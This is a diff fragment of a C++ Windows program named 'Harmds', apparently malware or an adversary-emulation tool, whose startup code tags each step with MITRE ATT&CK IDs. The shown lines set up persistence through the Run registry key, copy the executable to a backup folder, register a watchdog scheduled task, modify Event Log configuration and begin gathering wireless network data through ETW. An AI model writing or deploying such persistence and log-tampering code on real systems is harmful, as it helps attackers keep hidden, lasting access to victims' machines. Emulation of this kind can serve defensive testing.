@@ -54,13 +54,13 @@ int main() {
 	// Program startup sequence //
 	//////////////////////////////
 
-	// Adds registry keys
-	OutputDebugStringW(L"[KD - HARMDS] Reg keys added (T1547.001)\n");
-	//SORRY BUT REQUIRES ADMIN and I tested on Release and runtime library as  /MT
-	 wchar_t exeBuffer[MAX_PATH];
+	OutputDebugStringW(L"[KD - HARMDS] Begining persistence mechanisims\n");
+
+	wchar_t exeBuffer[MAX_PATH];
 	GetModuleFileNameW(nullptr, exeBuffer, MAX_PATH);
 	std::wstring primaryPath = exeBuffer;
 
+	// Adds registry keys
 	std::wstring backupPath = L"C:\\Users\\Administrator\\cmdBackup\\Harmds.exe";
 	std::wstring runKeyPath = L"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run";
 
@@ -69,15 +69,17 @@ int main() {
 		harmds.ensurePersistence(L"Harmds", primaryPath);
 	}
 
+	OutputDebugStringW(L"[KD - HARMDS] Reg keys added (T1547.001)\n");
+
 	persistence::copyToBackup(primaryPath, L"C:\\Users\\Administrator\\cmdBackup");
 	persistence::registerWatchdogTask(primaryPath, backupPath);
 
-	//end of persistence
+	OutputDebugStringW(L"[KD - HARMDS] Scheduled task created (T1053.005)\n");
 
 	// Modifies EventViewer's config
 	OutputDebugStringW(L"[KD - HARMDS] Event Log configuration is modified (T1685.001)\n");
 
-	// Waits till event viewer is full
+	// Waits till...
 	OutputDebugStringW(L"[KD - HARMDS] Event Log readiness condition reached\n");
 
 	// ETW time - grabs information about connected wireless networks
